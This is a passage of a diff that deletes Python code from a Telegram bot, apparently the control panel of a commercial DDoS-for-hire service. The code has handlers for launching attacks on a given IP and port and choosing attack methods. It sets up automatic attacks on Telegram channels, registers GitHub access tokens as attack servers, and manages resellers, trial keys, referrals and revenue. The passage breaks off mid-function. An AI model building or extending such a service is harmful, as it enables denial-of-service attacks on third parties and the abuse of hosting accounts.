-async def handle_button_press(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    user_id = update.effective_user.id
-    text = update.message.text
-    if is_user_banned(user_id) and text != "❓ Help":
-        conn = sqlite3.connect(DB_PATH)
-        cursor = conn.cursor()
-        cursor.execute('SELECT ban_reason FROM users WHERE user_id = ?', (user_id,))
-        reason = cursor.fetchone()
-        conn.close()
-        await update.message.reply_text(
-            f"🚫 **YOU ARE BANNED**\n"
-            f"Reason: {reason[0] if reason else 'No reason provided'}"
-        )
-        return
-    if text == "« Back to Main Menu":
-        await start(update, context)
-        return
-    if text == "❌ Cancel":
-        if user_id in temp_data:
-            del temp_data[user_id]
-        reply_markup = get_main_keyboard(user_id)
-        await update.message.reply_text("❌ **OPERATION CANCELLED**", reply_markup=reply_markup)
-        return
-    if text == "🎯 Launch Attack":
-        await launch_attack_start(update, context, user_id)
-    elif text == "☠️ AUTO ATTACK":
-        await auto_attack_start(update, context, user_id)
-    elif text == "🛑 STOP AUTO ATTACK":
-        await stop_auto_attack_handler(update, context, user_id)
-    elif text == "📊 Check Status":
-        await check_status(update, user_id)
-    elif text == "🛑 Stop Attack":
-        await stop_attack_handler(update, context, user_id)
-    elif text == "📜 Attack History":
-        await show_attack_history(update, user_id)
-    elif text == "🎁 Referral System":
-        await show_referral_system(update, user_id)
-    elif text == "📝 My Profile":
-        await show_my_profile(update, user_id)
-    elif text == "👥 User Management":
-        await show_user_management(update, user_id)
-    elif text == "➕ Add User":
-        await add_user_start(update, user_id)
-    elif text == "➖ Remove User":
-        await remove_user_start(update, user_id)
-    elif text == "🔍 Search Users":
-        await search_users_start(update, user_id)
-    elif text == "🚫 Ban User":
-        await ban_user_start(update, user_id)
-    elif text == "✅ Unban User":
-        await unban_user_start(update, user_id)
-    elif text == "📋 Users List":
-        await show_users_list(update, user_id)
-    elif text == "⏳ Pending Requests":
-        await show_pending_requests(update, user_id)
-    elif text == "🔑 Generate Trial":
-        await generate_trial_start(update, user_id)
-    elif text == "📤 Export Users":
-        await export_users_handler(update, user_id)
-    elif text == "📥 Import Users":
-        await import_users_start(update, user_id)
-    elif text == "⚙️ Bot Settings":
-        await show_bot_settings(update, user_id)
-    elif text == "🔧 Toggle Maintenance":
-        await toggle_maintenance(update, user_id)
-    elif text == "🎨 Attack Methods":
-        await show_attack_methods(update, user_id)
-    elif text == "👑 Owner Panel":
-        await show_owner_panel(update, user_id)
-    elif text == "💾 Backup Database":
-        await backup_database_handler(update, user_id)
-    elif text == "♻️ Restore Database":
-        await restore_database_start(update, user_id)
-    elif text == "💵 Revenue Report":
-        await show_revenue_report(update, user_id)
-    elif text == "🎯 Set User Limit":
-        await set_user_limit_start(update, user_id)
-    elif text == "📢 Broadcast":
-        await broadcast_start(update, user_id)
-    elif text == "📤 Upload Binary":
-        await upload_binary_start(update, user_id)
-    elif text == "👑 Add Owner":
-        await add_owner_start(update, user_id)
-    elif text == "🗑️ Remove Owner":
-        await remove_owner_start(update, user_id)
-    elif text == "💰 Add Reseller":
-        await add_reseller_start(update, user_id)
-    elif text == "💰 Resellers List":
-        await show_resellers_list(update, user_id)
-    elif text == "📋 Owners List":
-        await show_owners_list(update, user_id)
-    elif text == "⏱️ Set Cooldown":
-        await set_cooldown_start(update, user_id)
-    elif text == "🎯 Set Max Attacks":
-        await set_max_attacks_start(update, user_id)
-    elif text == "🚀 Max Concurrent":
-        await set_max_concurrent_start(update, user_id)
-    elif text == "🚫 Auto-Ban Threshold":
-        await set_auto_ban_start(update, user_id)
-    elif text == "💬 Welcome Message":
-        await set_welcome_message_start(update, user_id)
-    elif text == "⏰ Rate Limit":
-        await set_rate_limit_start(update, user_id)
-    elif text == "🎁 Referral Bonus":
-        await set_referral_bonus_start(update, user_id)
-    elif text == "🧹 Cleanup Settings":
-        await show_cleanup_settings(update, user_id)
-    elif text == "🔑 Token Management":
-        await show_token_management(update, user_id)
-    elif text == "➕ Add Token":
-        await add_token_start(update, user_id)
-    elif text == "📋 List Tokens":
-        await list_tokens_handler(update, user_id)
-    elif text == "🗑️ Remove Token":
-        await remove_token_start(update, user_id)
-    elif text == "🏥 Check Health":
-        await check_token_health_handler(update, user_id)
-    elif text == "📊 Token Statistics":
-        await show_token_statistics(update, user_id)
-    elif text == "🔄 Auto-Rotate":
-        await auto_rotate_tokens_handler(update, user_id)
-    elif text == "⭐ Set Priority":
-        await set_token_priority_start(update, user_id)
-    elif text == "🧹 Remove Expired":
-        await remove_expired_tokens_handler(update, user_id)
-    elif text == "📈 Statistics":
-        await show_statistics_menu(update, user_id)
-    elif text == "📊 Attack Stats":
-        await show_attack_statistics(update, user_id)
-    elif text == "👥 User Stats":
-        await show_user_statistics(update, user_id)
-    elif text == "📋 Activity Logs":
-        await show_activity_logs(update, user_id)
-    elif text == "❓ Help":
-        await show_help(update, user_id)
-    else:
-        await handle_text_input(update, context, user_id, text)
-
-async def auto_attack_start(update: Update, context: ContextTypes.DEFAULT_TYPE, user_id):
-    if not can_user_attack(user_id):
-        await update.message.reply_text("⚠️ **ACCESS DENIED**")
-        return
-    
-    existing = get_user_auto_targets(user_id)
-    if existing:
-        keyboard = []
-        for target in existing:
-            keyboard.append([InlineKeyboardButton(
-                f"🗑️ Remove: {target[2]}",
-                callback_data=f"auto_remove_{target[0]}"
-            )])
-        keyboard.append([InlineKeyboardButton("➕ Add New Target", callback_data="auto_add_new")])
-        keyboard.append([InlineKeyboardButton("❌ Cancel", callback_data="cancel_operation")])
-        reply_markup = InlineKeyboardMarkup(keyboard)
-        await update.message.reply_text(
-            "☠️ **AUTO ATTACK TARGETS**\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            "Your active auto-attack targets:",
-            reply_markup=reply_markup
-        )
-        return
-    
-    temp_data[user_id] = {"step": "auto_channel_input"}
-    reply_markup = get_cancel_keyboard()
-    await update.message.reply_text(
-        "☠️ **AUTO ATTACK - SETUP**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "📺 Send channel username:\n\n"
-        "Example: `@channelname`",
-        reply_markup=reply_markup
-    )
-
-async def stop_auto_attack_handler(update: Update, context: ContextTypes.DEFAULT_TYPE, user_id):
-    if not can_user_attack(user_id):
-        await update.message.reply_text("⚠️ **ACCESS DENIED**")
-        return
-    
-    existing = get_user_auto_targets(user_id)
-    if not existing:
-        await update.message.reply_text(
-            "✅ **NO AUTO ATTACKS**\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            "You have no active auto-attack targets."
-        )
-        return
-    
-    keyboard = []
-    for target in existing:
-        target_id, uid, channel_username, methods, duration, status, created_at, last_triggered = target
-        keyboard.append([InlineKeyboardButton(
-            f"⏸️ Stop: {channel_username}",
-            callback_data=f"auto_stop_{target_id}"
-        )])
-    keyboard.append([InlineKeyboardButton("🛑 Stop ALL Auto Attacks", callback_data="auto_stop_all")])
-    keyboard.append([InlineKeyboardButton("❌ Cancel", callback_data="cancel_operation")])
-    reply_markup = InlineKeyboardMarkup(keyboard)
-    
-    await update.message.reply_text(
-        "🛑 **STOP AUTO ATTACK**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Select auto-attack to stop:",
-        reply_markup=reply_markup
-    )
-
-async def auto_method_select(update: Update, context: ContextTypes.DEFAULT_TYPE, user_id):
-    keyboard = []
-    for i in range(0, len(ATTACK_METHODS), 2):
-        row = []
-        row.append(InlineKeyboardButton(ATTACK_METHODS[i], callback_data=f"auto_method_{i}"))
-        if i + 1 < len(ATTACK_METHODS):
-            row.append(InlineKeyboardButton(ATTACK_METHODS[i + 1], callback_data=f"auto_method_{i+1}"))
-        keyboard.append(row)
-    keyboard.append([InlineKeyboardButton("☠️ ALL METHODS", callback_data="auto_method_all")])
-    keyboard.append([InlineKeyboardButton("❌ Cancel", callback_data="cancel_operation")])
-    reply_markup = InlineKeyboardMarkup(keyboard)
-    await update.message.reply_text(
-        "☠️ **SELECT ATTACK METHOD**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Pick one or select ALL:",
-        reply_markup=reply_markup
-    )
-
-async def launch_attack_start(update: Update, context: ContextTypes.DEFAULT_TYPE, user_id):
-    can_start, message = can_start_attack(user_id)
-    if not can_start:
-        await update.message.reply_text(message)
-        return
-    tokens = get_all_tokens()
-    if not tokens:
-        await update.message.reply_text("❌ **NO SERVERS AVAILABLE**\nNo servers available. Contact admin.")
-        return
-    temp_data[user_id] = {"step": "attack_ip"}
-    reply_markup = get_cancel_keyboard()
-    await update.message.reply_text(
-        "🎯 **LAUNCH ATTACK - STEP 1/4**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Send target IP address:\n\n"
-        "Example: `192.168.1.1`",
-        reply_markup=reply_markup
-    )
-
-async def check_status(update: Update, user_id):
-    if not current_attacks:
-        await update.message.reply_text(
-            "✅ **NO ACTIVE ATTACKS**\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            "No attacks currently running.\n"
-            "You can start a new attack."
-        )
-        return
-    message = "🔥 **ACTIVE ATTACKS**\n━━━━━━━━━━━━━━━━━━━━\n\n"
-    for attack_id, attack in current_attacks.items():
-        elapsed = int(time.time() - attack['start_time'])
-        remaining = max(0, int(attack['estimated_end_time'] - time.time()))
-        message += (
-            f"🆔 Attack #{attack_id}\n"
-            f"🌐 Target: `{attack['ip']}:{attack['port']}`\n"
-            f"⚡ Method: {attack['method']}\n"
-            f"⏱️ Elapsed: {elapsed}s\n"
-            f"⏳ Remaining: {remaining}s\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n\n"
-        )
-    await update.message.reply_text(message)
-
-async def stop_attack_handler(update: Update, context: ContextTypes.DEFAULT_TYPE, user_id):
-    if not current_attacks:
-        await update.message.reply_text("❌ **NO ACTIVE ATTACKS**\nNo attacks to stop.")
-        return
-    keyboard = []
-    for attack_id, attack in current_attacks.items():
-        keyboard.append([InlineKeyboardButton(
-            f"Stop Attack #{attack_id} ({attack['ip']}:{attack['port']})",
-            callback_data=f"stop_attack_{attack_id}"
-        )])
-    keyboard.append([InlineKeyboardButton("Stop All Attacks", callback_data="stop_all_attacks")])
-    keyboard.append([InlineKeyboardButton("❌ Cancel", callback_data="cancel_operation")])
-    reply_markup = InlineKeyboardMarkup(keyboard)
-    await update.message.reply_text("Select attack to stop:", reply_markup=reply_markup)
-
-async def show_attack_history(update: Update, user_id):
-    history = get_user_attack_history(user_id, 10)
-    if not history:
-        await update.message.reply_text("📜 **NO ATTACK HISTORY**\nYou haven't performed any attacks yet.")
-        return
-    message = "📜 **YOUR ATTACK HISTORY**\n━━━━━━━━━━━━━━━━━━━━\n\n"
-    for i, (ip, port, duration, method, start_time, status, success_rate) in enumerate(history, 1):
-        date = datetime.fromtimestamp(start_time).strftime("%Y-%m-%d %H:%M")
-        message += (
-            f"{i}. **Attack on {date}**\n"
-            f"   🌐 Target: `{ip}:{port}`\n"
-            f"   ⚡ Method: {method}\n"
-            f"   ⏱️ Duration: {duration}s\n"
-            f"   📊 Status: {status}\n"
-            f"   ✅ Success: {success_rate:.1f}%\n\n"
-        )
-    await update.message.reply_text(message)
-
-async def show_referral_system(update: Update, user_id):
-    stats = get_referral_stats(user_id)
-    bonus_days = get_setting('referral_bonus_days', '3')
-    message = (
-        f"🎁 **REFERRAL SYSTEM**\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n\n"
-        f"📝 **Your Referral Code:**\n`{stats['referral_code']}`\n\n"
-        f"📊 **Your Stats:**\n"
-        f"• Total Referrals: {stats['total_referrals']}\n"
-        f"• Bonus Days Earned: {stats['bonus_days_earned']}\n\n"
-        f"💡 **How it works:**\n"
-        f"Share your referral code with friends.\n"
-        f"When they use your code, you get {bonus_days} bonus days!\n\n"
-        f"To use a referral code, send:\n"
-        f"`/redeem CODE`"
-    )
-    await update.message.reply_text(message)
-
-async def show_my_profile(update: Update, user_id):
-    user_info = get_user_info(user_id)
-    if not user_info:
-        await update.message.reply_text("❌ **USER NOT FOUND**")
-        return
-    (uid, username, role, expiry, banned, ban_reason, added_by, added_date, 
-     custom_limit, failed_attacks, ref_code, referred_by, total_attacks) = user_info
-    role_display = {
-        'primary_owner': '👑 PRIMARY OWNER',
-        'owner': '👑 OWNER',
-        'limited_owner': '👑 LIMITED OWNER',
-        'admin': '🛡️ ADMIN',
-        'reseller': '💰 RESELLER',
-        'user': '👤 USER'
-    }.get(role, '👤 USER')
-    if expiry == "LIFETIME":
-        expiry_display = "♾️ Lifetime"
-    else:
-        try:
-            expiry_time = float(expiry)
-            expiry_date = datetime.fromtimestamp(expiry_time).strftime("%Y-%m-%d %H:%M")
-            expiry_display = expiry_date
-        except:
-            expiry_display = "Unknown"
-    user_limit = get_user_attack_limit(user_id)
-    remaining = user_limit - total_attacks
-    message = (
-        f"📝 **YOUR PROFILE**\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n\n"
-        f"👤 **Username:** @{username}\n"
-        f"🆔 **User ID:** `{uid}`\n"
-        f"🏆 **Role:** {role_display}\n"
-        f"📅 **Expires:** {expiry_display}\n"
-        f"🎯 **Attack Limit:** {user_limit}\n"
-        f"✅ **Attacks Used:** {total_attacks}\n"
-        f"📊 **Remaining:** {remaining}\n"
-        f"❌ **Failed Attacks:** {failed_attacks}\n"
-        f"🎁 **Referral Code:** `{ref_code}`\n"
-        f"📆 **Joined:** {added_date}"
-    )
-    if banned:
-        message += f"\n\n🚫 **BANNED**\nReason: {ban_reason or 'No reason'}"
-    await update.message.reply_text(message)
-
-async def show_user_management(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ **ACCESS DENIED**")
-        return
-    message = (
-        "👥 **USER MANAGEMENT**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Manage users, approvals, and more\n\n"
-        "Select an option below:"
-    )
-    reply_markup = get_user_management_keyboard()
-    await update.message.reply_text(message, reply_markup=reply_markup)
-
-async def add_user_start(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ **ACCESS DENIED**")
-        return
-    temp_data[user_id] = {"step": "add_user_id"}
-    reply_markup = get_cancel_keyboard()
-    await update.message.reply_text(
-        "➕ **ADD USER - STEP 1/2**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Send the user ID to add:\n\n"
-        "Example: `123456789`",
-        reply_markup=reply_markup
-    )
-
-async def remove_user_start(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    temp_data[user_id] = {"step": "remove_user_id"}
-    reply_markup = get_cancel_keyboard()
-    await update.message.reply_text(
-        "➖ **REMOVE USER**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Send the user ID to remove:\n\n"
-        "Example: `123456789`",
-        reply_markup=reply_markup
-    )
-
-async def search_users_start(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    temp_data[user_id] = {"step": "search_users"}
-    reply_markup = get_cancel_keyboard()
-    await update.message.reply_text(
-        "🔍 **SEARCH USERS**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Send user ID or username to search:\n\n"
-        "Example: `123456789` or `john`",
-        reply_markup=reply_markup
-    )
-
-async def ban_user_start(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    temp_data[user_id] = {"step": "ban_user_id"}
-    reply_markup = get_cancel_keyboard()
-    await update.message.reply_text(
-        "🚫 **BAN USER - STEP 1/2**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Send the user ID to ban:\n\n"
-        "Example: `123456789`",
-        reply_markup=reply_markup
-    )
-
-async def unban_user_start(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    temp_data[user_id] = {"step": "unban_user_id"}
-    reply_markup = get_cancel_keyboard()
-    await update.message.reply_text(
-        "✅ **UNBAN USER**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Send the user ID to unban:\n\n"
-        "Example: `123456789`",
-        reply_markup=reply_markup
-    )
-
-async def show_users_list(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT user_id, username, role, total_attacks, banned FROM users LIMIT 50')
-    users = cursor.fetchall()
-    conn.close()
-    if not users:
-        await update.message.reply_text("📭 **NO USERS FOUND**")
-        return
-    message = "📋 **USERS LIST** (First 50)\n━━━━━━━━━━━━━━━━━━━━\n\n"
-    for uid, uname, role, attacks, banned in users:
-        ban_icon = "🚫" if banned else "✅"
-        message += f"{ban_icon} `{uid}` - @{uname} ({role}) - {attacks} attacks\n"
-    await update.message.reply_text(message)
-
-async def show_pending_requests(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT user_id, username, request_date FROM pending_users')
-    pending = cursor.fetchall()
-    conn.close()
-    if not pending:
-        await update.message.reply_text("✅ **NO PENDING REQUESTS**")
-        return
-    message = "⏳ **PENDING REQUESTS**\n━━━━━━━━━━━━━━━━━━━━\n\n"
-    for uid, uname, req_date in pending:
-        message += f"• `{uid}` - @{uname}\n  Requested: {req_date}\n\n"
-    await update.message.reply_text(message)
-
-async def generate_trial_start(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    keyboard = [
-        [InlineKeyboardButton("6 Hours", callback_data="trial_6"),
-         InlineKeyboardButton("12 Hours", callback_data="trial_12"),
-         InlineKeyboardButton("24 Hours", callback_data="trial_24")],
-        [InlineKeyboardButton("48 Hours", callback_data="trial_48"),
-         InlineKeyboardButton("72 Hours", callback_data="trial_72")],
-        [InlineKeyboardButton("❌ Cancel", callback_data="cancel_operation")]
-    ]
-    reply_markup = InlineKeyboardMarkup(keyboard)
-    await update.message.reply_text(
-        "🔑 **GENERATE TRIAL KEY**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Select trial duration:",
-        reply_markup=reply_markup
-    )
-
-async def export_users_handler(update: Update, user_id):
-    if not is_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    await update.message.reply_text("📤 **EXPORTING USERS...**")
-    try:
-        filename = export_users_csv()
-        with open(filename, 'rb') as f:
-            await update.message.reply_document(document=f, filename=filename)
-        os.remove(filename)
-        log_activity(user_id, "export_users", f"Exported users to {filename}")
-    except Exception as e:
-        await update.message.reply_text(f"❌ **ERROR**\n{str(e)}")
-
-async def import_users_start(update: Update, user_id):
-    if not is_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    temp_data[user_id] = {"step": "import_users"}
-    reply_markup = get_cancel_keyboard()
-    await update.message.reply_text(
-        "📥 **IMPORT USERS**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Send CSV file with columns:\n"
-        "UserID, Username, Role, Expiry\n\n"
-        "Example format:\n"
-        "123456789,john,user,LIFETIME",
-        reply_markup=reply_markup
-    )
-
-async def show_bot_settings(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    maintenance = int(get_setting('maintenance_mode', '0'))
-    cooldown = get_setting('cooldown_duration', '40')
-    max_attacks = get_setting('max_attacks', '40')
-    max_concurrent = get_setting('max_concurrent_attacks', '3')
-    auto_ban = get_setting('auto_ban_threshold', '5')
-    message = (
-        f"⚙️ **BOT SETTINGS**\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n\n"
-        f"🔧 Maintenance: {'ON' if maintenance else 'OFF'}\n"
-        f"⏱️ Cooldown: {cooldown}s\n"
-        f"🎯 Max Attacks: {max_attacks}\n"
-        f"🚀 Max Concurrent: {max_concurrent}\n"
-        f"🚫 Auto-Ban Threshold: {auto_ban}\n\n"
-        f"Select an option to modify:"
-    )
-    reply_markup = get_bot_settings_keyboard()
-    await update.message.reply_text(message, reply_markup=reply_markup)
-
-async def toggle_maintenance(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    current = int(get_setting('maintenance_mode', '0'))
-    new_value = 0 if current else 1
-    set_setting('maintenance_mode', str(new_value))
-    status = "ENABLED" if new_value else "DISABLED"
-    await update.message.reply_text(f"✅ **MAINTENANCE MODE {status}**")
-    log_activity(user_id, "toggle_maintenance", f"Set to {status}")
-
-async def show_attack_methods(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    message = "🎨 **AVAILABLE ATTACK METHODS**\n━━━━━━━━━━━━━━━━━━━━\n\n"
-    for i, method in enumerate(ATTACK_METHODS, 1):
-        message += f"{i}. {method}\n"
-    await update.message.reply_text(message)
-
-async def show_owner_panel(update: Update, user_id):
-    if not is_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    message = (
-        "👑 **OWNER PANEL**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Owner-only management options\n\n"
-        "Select an option below:"
-    )
-    reply_markup = get_owner_panel_keyboard()
-    await update.message.reply_text(message, reply_markup=reply_markup)
-
-async def backup_database_handler(update: Update, user_id):
-    if not is_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    await update.message.reply_text("💾 **CREATING BACKUP...**")
-    try:
-        backup_file = backup_database()
-        with open(backup_file, 'rb') as f:
-            await update.message.reply_document(document=f, filename=backup_file)
-        os.remove(backup_file)
-        log_activity(user_id, "backup_database", f"Created backup: {backup_file}")
-        await update.message.reply_text("✅ **BACKUP COMPLETED**")
-    except Exception as e:
-        await update.message.reply_text(f"❌ **ERROR**\n{str(e)}")
-
-async def show_revenue_report(update: Update, user_id):
-    if not is_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT SUM(amount) FROM revenue')
-    total = cursor.fetchone()[0] or 0
-    cursor.execute('SELECT transaction_type, SUM(amount) FROM revenue GROUP BY transaction_type')
-    breakdown = cursor.fetchall()
-    cursor.execute('SELECT date, SUM(amount) FROM revenue GROUP BY date ORDER BY date DESC LIMIT 7')
-    recent = cursor.fetchall()
-    conn.close()
-    message = f"💵 **REVENUE REPORT**\n━━━━━━━━━━━━━━━━━━━━\n\n"
-    message += f"💰 **Total Revenue:** ${total:.2f}\n\n"
-    if breakdown:
-        message += "📊 **Breakdown by Type:**\n"
-        for trans_type, amount in breakdown:
-            message += f"• {trans_type}: ${amount:.2f}\n"
-        message += "\n"
-    if recent:
-        message += "📅 **Recent 7 Days:**\n"
-        for date, amount in recent:
-            message += f"• {date}: ${amount:.2f}\n"
-    await update.message.reply_text(message)
-
-async def set_user_limit_start(update: Update, user_id):
-    if not is_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    temp_data[user_id] = {"step": "set_limit_user_id"}
-    reply_markup = get_cancel_keyboard()
-    await update.message.reply_text(
-        "🎯 **SET USER LIMIT - STEP 1/2**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Send the user ID:\n\n"
-        "Example: `123456789`",
-        reply_markup=reply_markup
-    )
-
-async def show_token_management(update: Update, user_id):
-    if not is_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    tokens = get_all_tokens()
-    message = (
-        f"🔑 **TOKEN MANAGEMENT**\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"Total Servers: {len(tokens)}\n\n"
-        f"Select an option below:"
-    )
-    reply_markup = get_token_management_keyboard()
-    await update.message.reply_text(message, reply_markup=reply_markup)
-
-async def add_token_start(update: Update, user_id):
-    if not is_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    temp_data[user_id] = {"step": "add_token"}
-    reply_markup = get_cancel_keyboard()
-    await update.message.reply_text(
-        "➕ **ADD TOKEN**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Send GitHub personal access token:\n\n"
-        "Example: `ghp_xxxxxxxxxxxx`",
-        reply_markup=reply_markup
-    )
-
-async def list_tokens_handler(update: Update, user_id):
-    if not is_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    tokens = get_all_tokens()
-    if not tokens:
-        await update.message.reply_text("📭 **NO TOKENS FOUND**")
-        return
-    message = "📋 **TOKENS LIST**\n━━━━━━━━━━━━━━━━━━━━\n\n"
-    for i, token in enumerate(tokens, 1):
-        (token_id, token_str, username, repo, added_date, status, 
-         health_score, total_attacks, last_used, priority) = token
-        health_icon = "🟢" if health_score > 80 else "🟡" if health_score > 50 else "🔴"
-        message += (
-            f"{i}. {health_icon} **{username}**\n"
-            f"   Repo: {repo}\n"
-            f"   Health: {health_score}%\n"
-            f"   Attacks: {total_attacks}\n"
-            f"   Priority: {priority}\n\n"
-        )
-    await update.message.reply_text(message)
-
-async def check_token_health_handler(update: Update, user_id):
-    if not is_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    await update.message.reply_text("🏥 **CHECKING TOKEN HEALTH...**")
-    healthy, unhealthy = check_token_health()
-    await update.message.reply_text(
-        f"✅ **HEALTH CHECK COMPLETED**\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"🟢 Healthy: {healthy}\n"
-        f"🔴 Unhealthy: {unhealthy}"
-    )
-    log_activity(user_id, "check_token_health", f"Healthy: {healthy}, Unhealthy: {unhealthy}")
-
-async def show_token_statistics(update: Update, user_id):
-    if not is_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    stats = get_token_statistics()
-    if not stats:
-        await update.message.reply_text("📭 **NO TOKEN DATA**")
-        return
-    message = "📊 **TOKEN STATISTICS**\n━━━━━━━━━━━━━━━━━━━━\n\n"
-    for username, repo, total_attacks, health, priority, last_used in stats[:10]:
-        last_used_str = "Never" if not last_used else datetime.fromtimestamp(last_used).strftime("%Y-%m-%d %H:%M")
-        message += (
-            f"**{username}**\n"
-            f"• Attacks: {total_attacks}\n"
-            f"• Health: {health}%\n"
-            f"• Priority: {priority}\n"
-            f"• Last Used: {last_used_str}\n\n"
-        )
-    await update.message.reply_text(message)
-
-async def show_statistics_menu(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    message = (
-        "📈 **STATISTICS & ANALYTICS**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "View detailed statistics\n\n"
-        "Select an option below:"
-    )
-    reply_markup = get_statistics_keyboard()
-    await update.message.reply_text(message, reply_markup=reply_markup)
-
-async def show_attack_statistics(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    stats = get_attack_statistics()
-    message = (
-        f"📊 **ATTACK STATISTICS**\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n\n"
-        f"🎯 Total Attacks: {stats['total_attacks']}\n"
-        f"✅ Successful: {stats['successful_attacks']}\n"
-        f"📈 Success Rate: {stats['avg_success_rate']:.1f}%\n\n"
-    )
-    if stats['top_users']:
-        message += "🔥 **Top Users:**\n"
-        for username, count in stats['top_users']:
-            message += f"• @{username}: {count} attacks\n"
-    await update.message.reply_text(message)
-
-async def show_user_statistics(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT COUNT(*) FROM users')
-    total_users = cursor.fetchone()[0]
-    cursor.execute('SELECT COUNT(*) FROM users WHERE role = "user"')
-    regular_users = cursor.fetchone()[0]
-    cursor.execute('SELECT COUNT(*) FROM users WHERE role IN ("owner", "primary_owner", "limited_owner")')
-    owners = cursor.fetchone()[0]
-    cursor.execute('SELECT COUNT(*) FROM users WHERE role = "admin"')
-    admins = cursor.fetchone()[0]
-    cursor.execute('SELECT COUNT(*) FROM users WHERE banned = 1')
-    banned = cursor.fetchone()[0]
-    conn.close()
-    message = (
-        f"👥 **USER STATISTICS**\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n\n"
-        f"📊 Total Users: {total_users}\n"
-        f"👤 Regular Users: {regular_users}\n"
-        f"👑 Owners: {owners}\n"
-        f"🛡️ Admins: {admins}\n"
-        f"🚫 Banned: {banned}"
-    )
-    await update.message.reply_text(message)
-
-async def show_activity_logs(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('''
-        SELECT u.username, a.action, a.details, a.timestamp
-        FROM activity_logs a
-        JOIN users u ON a.user_id = u.user_id
-        ORDER BY a.timestamp DESC
-        LIMIT 20
-    ''')
-    logs = cursor.fetchall()
-    conn.close()
-    if not logs:
-        await update.message.reply_text("📭 **NO ACTIVITY LOGS**")
-        return
-    message = "📋 **RECENT ACTIVITY LOGS**\n━━━━━━━━━━━━━━━━━━━━\n\n"
-    for username, action, details, timestamp in logs:
